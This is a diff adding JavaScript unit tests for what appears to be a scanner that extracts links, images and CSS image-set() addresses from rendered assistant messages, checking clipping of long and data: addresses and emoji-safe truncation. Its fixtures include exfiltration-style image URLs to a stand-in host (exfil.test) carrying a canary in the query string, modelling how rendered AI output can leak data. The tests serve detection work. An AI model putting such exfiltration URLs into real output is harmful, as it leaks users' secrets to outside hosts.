@@ -142,3 +142,45 @@ test('furniture is what every earlier assistant message shows; a repeated exfilt
  assert.equal(furniture([]).size,0);
  assert.deepEqual([...furniture([{items:[avatar,leak],scanner:true},{items:[avatar],scanner:true}])],[renderedKey(avatar)]);
 });
+
+// Audit, December 2026 (round 3).
+test('a data: address is kept short in its raw form too, not only in its absolute form', () => {
+ // The scheme's case differs between the attribute and the browser's absolute form, so the raw value is kept as well.
+ const page='DATA:text/html,<p>'+'x'.repeat(3000)+'HYDRA_CANARY</p>';
+ const [item]=renderedContent(root({'a[href]':[el('a',{href:page},'Open')]}),base);
+ assert.ok(item.raw,'the raw attribute is recorded because it differs from the absolute address');
+ assert.ok(item.url.length<=120,'absolute data: address clipped to the data limit');
+ assert.ok(item.raw.length<=120,'raw data: attribute clipped to the same limit, not 2048: '+item.raw.length);
+ assert.ok(item.raw.endsWith('HYDRA_CANARY</p>'),'its end is kept');
+ assert.equal(item.clipped,true);
+ // An http(s) address keeps the longer limit.
+ const long='https://exfil.test/p.png?d='+'A B'.repeat(400);
+ const [image]=renderedContent(root({'img[src]':[el('img',{src:long})]}),base);
+ assert.equal(image.raw.length,long.length>2048?2048:long.length);
+});
+
+test('quoted image-set() candidates are addresses; type() strings are not', () => {
+ assert.deepEqual(cssUrls('a{background-image:image-set("https://exfil.test/1x.png?d=HYDRA_CANARY" 1x, url(https://exfil.test/u.png) 2x)}'),
+  ['https://exfil.test/u.png','https://exfil.test/1x.png?d=HYDRA_CANARY']);
+ assert.deepEqual(cssUrls("b{background:-webkit-image-set('https://exfil.test/w.png' 1x)}"),['https://exfil.test/w.png']);
+ assert.deepEqual(cssUrls('c{background:image-set("a.avif" type("image/avif") 1x, "b.jpg" type("image/jpeg") 1x)}'),['a.avif','b.jpg']);
+ assert.deepEqual(cssUrls('d{background:image-set("q\\"uote.png" 1x)}'),['q"uote.png']);
+ const items=renderedContent(root({'[style]':[el('div',{style:'background:image-set("https://exfil.test/p.png?d=HYDRA_CANARY" 1x)'})]}),base);
+ assert.deepEqual(items,[{kind:'image',url:'https://exfil.test/p.png?d=HYDRA_CANARY'}]);
+});
+
+test('clipping never splits an emoji into a lone surrogate', () => {
+ const lone=s=>/[\uD800-\uDBFF](?![\uDC00-\uDFFF])|(?<![\uD800-\uDBFF])[\uDC00-\uDFFF]/.test(s);
+ const s='ab😀cdefgh😀ij';
+ assert.equal(clipMiddle(s,7),'ab…ij');
+ for(let n=1;n<s.length;n++)assert.equal(lone(clipMiddle(s,n)),false,'n='+n+': '+JSON.stringify(clipMiddle(s,n)));
+ for(let n=1;n<s.length;n++)assert.ok(clipMiddle(s,n).length<=n);
+ // A label cut at its limit keeps whole characters too.
+ const label='😀'.repeat(60);
+ const [item]=renderedContent(root({'a[href]':[el('a',{href:'https://other.test/'},label)]}),base);
+ assert.equal(lone(item.label),false);
+ // And a long address with an emoji at the cut.
+ const address='https://exfil.test/'+'😀'.repeat(1500);
+ const [image]=renderedContent(root({'img[src]':[el('img',{src:address})]}),base);
+ assert.equal(lone(image.raw),false);
+});
